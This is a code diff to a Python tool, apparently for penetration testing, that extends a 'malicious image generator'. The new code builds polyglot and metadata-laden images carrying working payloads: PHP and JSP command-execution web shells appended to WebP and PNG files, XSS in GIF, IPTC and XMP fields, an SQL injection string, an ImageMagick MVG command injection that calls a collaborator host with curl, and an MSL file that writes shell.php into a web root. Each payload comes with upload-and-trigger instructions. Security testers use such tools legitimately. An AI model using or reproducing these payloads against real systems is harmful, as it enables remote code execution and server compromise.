@@ -366,34 +366,332 @@ class MaliciousImageGenerator:
         
         return svg_tests
     
-    def generate_report(self, tests, svg_tests):
+    def generate_modern_polyglots(self):
+        """Genera polyglots con formatos modernos (WebP, PNG, GIF)"""
+        modern_tests = []
+        idx = 1
+        
+        # WebP + PHP Polyglot
+        try:
+            img = self.create_base_image()
+            filename = f"modern{idx:02d}_webp_php.webp"
+            filepath = os.path.join(self.output_dir, filename)
+            
+            # Guardar como WebP
+            img.save(filepath, format='WEBP', quality=80)
+            
+            # Añadir código PHP al final
+            php_code = b"\n<?php system($_GET['cmd']); ?>"
+            with open(filepath, 'ab') as f:
+                f.write(php_code)
+            
+            modern_tests.append({
+                "id": idx,
+                "filename": filename,
+                "type": "WebP Polyglot",
+                "payload": "WebP + PHP",
+                "description": "Valid WebP with embedded PHP code",
+                "instructions": "Upload as WebP. Try to access as PHP: /uploads/" + filename + "?cmd=id"
+            })
+            idx += 1
+        except Exception as e:
+            print(f"Warning: WebP generation failed: {e}")
+        
+        # PNG + JSP Polyglot
+        img = self.create_base_image()
+        filename = f"modern{idx:02d}_png_jsp.png"
+        filepath = os.path.join(self.output_dir, filename)
+        
+        # Guardar como PNG
+        img.save(filepath, format='PNG')
+        
+        # Añadir código JSP en chunk tEXt
+        jsp_code = b'<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>'
+        with open(filepath, 'rb') as f:
+            png_data = f.read()
+        
+        # Insertar antes del IEND chunk
+        iend_pos = png_data.rfind(b'IEND')
+        if iend_pos > 0:
+            chunk_data = jsp_code
+            chunk_type = b'tEXt'
+            chunk_len = len(chunk_data).to_bytes(4, 'big')
+            
+            import zlib
+            crc = zlib.crc32(chunk_type + chunk_data) & 0xffffffff
+            chunk_crc = crc.to_bytes(4, 'big')
+            
+            new_png = png_data[:iend_pos] + chunk_len + chunk_type + chunk_data + chunk_crc + png_data[iend_pos:]
+            
+            with open(filepath, 'wb') as f:
+                f.write(new_png)
+        
+        modern_tests.append({
+            "id": idx,
+            "filename": filename,
+            "type": "PNG Polyglot",
+            "payload": "PNG + JSP",
+            "description": "Valid PNG with JSP in tEXt chunk",
+            "instructions": "Upload as PNG. Try to access as JSP: /uploads/" + filename + "?cmd=id"
+        })
+        idx += 1
+        
+        # GIF + JavaScript Polyglot
+        filename = f"modern{idx:02d}_gif_js.gif"
+        filepath = os.path.join(self.output_dir, filename)
+        
+        # GIF mínimo válido
+        gif_header = b'GIF89a'
+        gif_screen = b'\x01\x00\x01\x00\x00\x00\x00'  # 1x1 screen
+        gif_image = b'\x2C\x00\x00\x00\x00\x01\x00\x01\x00\x00\x02\x02\x44\x01\x00'
+        gif_trailer = b'\x3B'
+        
+        js_code = b'\n<script>alert(document.domain)</script>'
+        
+        with open(filepath, 'wb') as f:
+            f.write(gif_header + gif_screen + gif_image + gif_trailer + js_code)
+        
+        modern_tests.append({
+            "id": idx,
+            "filename": filename,
+            "type": "GIF Polyglot",
+            "payload": "GIF + JavaScript",
+            "description": "Valid GIF with embedded JavaScript",
+            "instructions": "Upload as GIF. Access directly to execute JS: /uploads/" + filename
+        })
+        
+        return modern_tests
+    
+    def generate_metadata_advanced(self):
+        """Genera tests con metadata avanzada (IPTC, XMP, ICC)"""
+        metadata_tests = []
+        idx = 1
+        
+        # IPTC Injection
+        img = self.create_base_image()
+        filename = f"metadata{idx:02d}_iptc_injection.jpg"
+        filepath = os.path.join(self.output_dir, filename)
+        
+        # Guardar imagen base
+        img.save(filepath, format='JPEG', quality=95)
+        
+        # Añadir IPTC con payload
+        try:
+            from iptcinfo3 import IPTCInfo
+            iptc = IPTCInfo(filepath, force=True)
+            iptc['caption/abstract'] = f"<script>alert('IPTC XSS')</script>"
+            iptc['headline'] = self.collaborator_url
+            iptc['keywords'] = ["'; DROP TABLE users; --", "<?php system('id'); ?>"]
+            iptc.save()
+            
+            metadata_tests.append({
+                "id": idx,
+                "filename": filename,
+                "type": "IPTC Injection",
+                "payload": "XSS + SSRF + SQLi in IPTC",
+                "description": "Malicious payloads in IPTC metadata",
+                "instructions": "Upload normally. Check if IPTC fields reflected in response"
+            })
+            idx += 1
+        except Exception as e:
+            print(f"Warning: IPTC generation failed: {e}")
+        
+        # XMP Injection
+        img = self.create_base_image()
+        filename = f"metadata{idx:02d}_xmp_injection.jpg"
+        filepath = os.path.join(self.output_dir, filename)
+        
+        xmp_payload = f'''<?xpacket begin="" id="W5M0MpCehiHzreSzNTczkc9d"?>
+<x:xmpmeta xmlns:x="adobe:ns:meta/">
+  <rdf:RDF xmlns:rdf="http://www.w3.org/1999/02/22-rdf-syntax-ns#">
+    <rdf:Description rdf:about=""
+        xmlns:dc="http://purl.org/dc/elements/1.1/">
+      <dc:description><script>alert('XMP XSS')</script></dc:description>
+      <dc:creator>{self.collaborator_url}</dc:creator>
+      <dc:title><?php system($_GET['cmd']); ?></dc:title>
+    </rdf:Description>
+  </rdf:RDF>
+</x:xmpmeta>
+<?xpacket end="w"?>'''
+        
+        # Guardar imagen
+        img.save(filepath, format='JPEG', quality=95)
+        
+        # Insertar XMP
+        with open(filepath, 'rb') as f:
+            jpg_data = f.read()
+        
+        xmp_bytes = xmp_payload.encode('utf-8')
+        xmp_marker = b'\xFF\xE1' + (len(xmp_bytes) + 29).to_bytes(2, 'big') + b'http://ns.adobe.com/xap/1.0/\x00' + xmp_bytes
+        
+        # Insertar después del SOI
+        new_jpg = jpg_data[:2] + xmp_marker + jpg_data[2:]
+        
+        with open(filepath, 'wb') as f:
+            f.write(new_jpg)
+        
+        metadata_tests.append({
+            "id": idx,
+            "filename": filename,
+            "type": "XMP Injection",
+            "payload": "XSS + SSRF + PHP in XMP",
+            "description": "Malicious payloads in XMP metadata",
+            "instructions": "Upload normally. Check if XMP fields reflected or executed"
+        })
+        idx += 1
+        
+        # ICC Profile Exploitation
+        img = self.create_base_image()
+        filename = f"metadata{idx:02d}_icc_exploit.jpg"
+        filepath = os.path.join(self.output_dir, filename)
+        
+        # Crear ICC profile malicioso (oversized)
+        icc_payload = b'MALICIOUS_ICC_PROFILE' + b'\x00' * 10000 + self.collaborator_url.encode('utf-8')
+        
+        # Guardar con ICC profile
+        from PIL import ImageCms
+        try:
+            img.save(filepath, format='JPEG', quality=95, icc_profile=icc_payload)
+            
+            metadata_tests.append({
+                "id": idx,
+                "filename": filename,
+                "type": "ICC Profile Exploit",
+                "payload": "Oversized ICC + SSRF",
+                "description": "Malicious ICC color profile",
+                "instructions": "Upload normally. Monitor for parser issues or SSRF callback"
+            })
+        except Exception as e:
+            # Si falla, crear manualmente
+            img.save(filepath, format='JPEG', quality=95)
+            print(f"Warning: ICC profile injection failed: {e}")
+        
+        return metadata_tests
+    
+    def generate_imagemagick_exploits(self):
+        """Genera tests para explotar vulnerabilidades de ImageMagick"""
+        exploit_tests = []
+        idx = 1
+        
+        # MVG (ImageMagick Vector Graphics) - CVE-2016-3714 style
+        filename = f"exploit{idx:02d}_imagemagick_mvg.jpg"
+        filepath = os.path.join(self.output_dir, filename)
+        
+        mvg_payload = f'''push graphic-context
+viewbox 0 0 640 480
+fill 'url(https://example.com/image.jpg"|curl {self.collaborator_url})'
+pop graphic-context'''
+        
+        # Crear imagen con MVG embebido
+        img = self.create_base_image()
+        img.save(filepath, format='JPEG', quality=95)
+        
+        # Añadir MVG en comentario
+        with open(filepath, 'rb') as f:
+            jpg_data = f.read()
+        
+        comment_marker = b'\xFF\xFE' + len(mvg_payload.encode('utf-8')).to_bytes(2, 'big') + mvg_payload.encode('utf-8')
+        new_jpg = jpg_data[:2] + comment_marker + jpg_data[2:]
+        
+        with open(filepath, 'wb') as f:
+            f.write(new_jpg)
+        
+        exploit_tests.append({
+            "id": idx,
+            "filename": filename,
+            "type": "ImageMagick MVG",
+            "payload": "MVG RCE attempt",
+            "description": "ImageMagick MVG command injection",
+            "instructions": "Upload to server using ImageMagick. Check Burp Collaborator"
+        })
+        idx += 1
+        
+        # MSL (Magick Scripting Language) Injection
+        filename = f"exploit{idx:02d}_imagemagick_msl.msl"
+        filepath = os.path.join(self.output_dir, filename)
+        
+        msl_payload = f'''<?xml version="1.0" encoding="UTF-8"?>
+<image>
+  <read filename="caption:&lt;?php system($_GET['cmd']); ?&gt;" />
+  <write filename="/var/www/html/shell.php" />
+</image>'''
+        
+        with open(filepath, 'w') as f:
+            f.write(msl_payload)
+        
+        exploit_tests.append({
+            "id": idx,
+            "filename": filename,
+            "type": "ImageMagick MSL",
+            "payload": "MSL file write",
+            "description": "ImageMagick MSL arbitrary file write",
+            "instructions": "Upload as image. May write shell.php if ImageMagick processes MSL"
+        })
+        
+        return exploit_tests
+    
+    def generate_report(self, tests, svg_tests, modern_tests=None, metadata_tests=None, exploit_tests=None):
         """Genera reporte en Markdown"""
+        modern_tests = modern_tests or []
+        metadata_tests = metadata_tests or []
+        exploit_tests = exploit_tests or []
+        
+        total = len(tests) + len(svg_tests) + len(modern_tests) + len(metadata_tests) + len(exploit_tests)
+        
         report = f"""# Malicious Image Generator - Test Report
 
-## 📊 Summary
+## Summary
 
-- **Total JPG Tests:** {len(tests)}
-- **Total SVG Tests:** {len(svg_tests)}
-- **Output Directory:** `{self.output_dir}/`
-- **Collaborator URL:** `{self.collaborator_url}`
+- JPG Tests: {len(tests)}
+- SVG Tests: {len(svg_tests)}
+- Modern Polyglots: {len(modern_tests)}
+- Metadata Tests: {len(metadata_tests)}
+- ImageMagick Exploits: {len(exploit_tests)}
+- **Total Files: {total}**
+- Output: `{self.output_dir}/`
+- Collaborator: `{self.collaborator_url}`
 
 ---
 
-## 🖼️ JPG Tests Generated
+## JPG Tests
 
-| ID | Filename | Type | Payload | Instrucciones |
-|----|----------|------|---------|---------------|
+| ID | Filename | Type | Payload | Instructions |
+|----|----------|------|---------|--------------|
 """
         
         for test in tests:
             report += f"| {test['id']} | `{test['filename']}` | {test['type']} | {test['payload']} | {test['instructions']} |\n"
         
-        report += "\n---\n\n## 🎨 SVG Tests Generated\n\n"
-        report += "| Filename | Type | Instrucciones |\n"
+        report += "\n---\n\n## SVG Tests\n\n"
+        report += "| Filename | Type | Instructions |\n"
         report += "|----------|------|---------------|\n"
         
         for test in svg_tests:
             report += f"| `{test['filename']}` | {test['type']} | {test['instructions']} |\n"
+        
+        if modern_tests:
+            report += "\n---\n\n## Modern Polyglots\n\n"
+            report += "| ID | Filename | Type | Payload | Instructions |\n"
+            report += "|----|----------|------|---------|---------------|\n"
+            
+            for test in modern_tests:
+                report += f"| {test['id']} | `{test['filename']}` | {test['type']} | {test['payload']} | {test['instructions']} |\n"
+        
+        if metadata_tests:
+            report += "\n---\n\n## Advanced Metadata Tests\n\n"
+            report += "| ID | Filename | Type | Payload | Instructions |\n"
+            report += "|----|----------|------|---------|---------------|\n"
+            
+            for test in metadata_tests:
+                report += f"| {test['id']} | `{test['filename']}` | {test['type']} | {test['payload']} | {test['instructions']} |\n"
+        
+        if exploit_tests:
+            report += "\n---\n\n## ImageMagick Exploit Tests\n\n"
+            report += "| ID | Filename | Type | Payload | Instructions |\n"
+            report += "|----|----------|------|---------|---------------|\n"
+            
+            for test in exploit_tests:
+                report += f"| {test['id']} | `{test['filename']}` | {test['type']} | {test['payload']} | {test['instructions']} |\n"
         
         report += """
 ---
@@ -544,7 +842,11 @@ More info: cat MALICIOUS_IMAGE_GENERATOR.md
     
     tests = generator.generate_all_tests()
     svg_tests = generator.generate_svg_tests()
-    report_path = generator.generate_report(tests, svg_tests)
+    modern_tests = generator.generate_modern_polyglots()
+    metadata_tests = generator.generate_metadata_advanced()
+    exploit_tests = generator.generate_imagemagick_exploits()
+    
+    report_path = generator.generate_report(tests, svg_tests, modern_tests, metadata_tests, exploit_tests)
     
     if not args.quiet:
         # Mostrar tabla de JPG tests
@@ -561,8 +863,35 @@ More info: cat MALICIOUS_IMAGE_GENERATOR.md
         svg_rows = [[t['filename'], t['type'], t['instructions']] for t in svg_tests]
         print_table(svg_headers, svg_rows)
         
+        # Mostrar tabla de Modern Polyglots
+        print("\n\nModern Polyglots Generated:")
+        print("=" * 120)
+        modern_headers = ["ID", "Filename", "Type", "Payload", "Instructions"]
+        modern_rows = [[t['id'], t['filename'], t['type'], t['payload'], t['instructions']] for t in modern_tests]
+        print_table(modern_headers, modern_rows)
+        
+        # Mostrar tabla de Metadata Advanced
+        print("\n\nAdvanced Metadata Tests Generated:")
+        print("=" * 120)
+        metadata_headers = ["ID", "Filename", "Type", "Payload", "Instructions"]
+        metadata_rows = [[t['id'], t['filename'], t['type'], t['payload'], t['instructions']] for t in metadata_tests]
+        print_table(metadata_headers, metadata_rows)
+        
+        # Mostrar tabla de ImageMagick Exploits
+        print("\n\nImageMagick Exploit Tests Generated:")
+        print("=" * 120)
+        exploit_headers = ["ID", "Filename", "Type", "Payload", "Instructions"]
+        exploit_rows = [[t['id'], t['filename'], t['type'], t['payload'], t['instructions']] for t in exploit_tests]
+        print_table(exploit_headers, exploit_rows)
+        
+        total_files = len(tests) + len(svg_tests) + len(modern_tests) + len(metadata_tests) + len(exploit_tests)
         print(f"\n\nSummary:")
-        print(f"  Total files: {len(tests) + len(svg_tests)}")
+        print(f"  JPG tests: {len(tests)}")
+        print(f"  SVG tests: {len(svg_tests)}")
+        print(f"  Modern polyglots: {len(modern_tests)}")
+        print(f"  Metadata tests: {len(metadata_tests)}")
+        print(f"  ImageMagick exploits: {len(exploit_tests)}")
+        print(f"  Total files: {total_files}")
         print(f"  Output directory: {args.output}/")
         print(f"  Report saved: {report_path}")
 
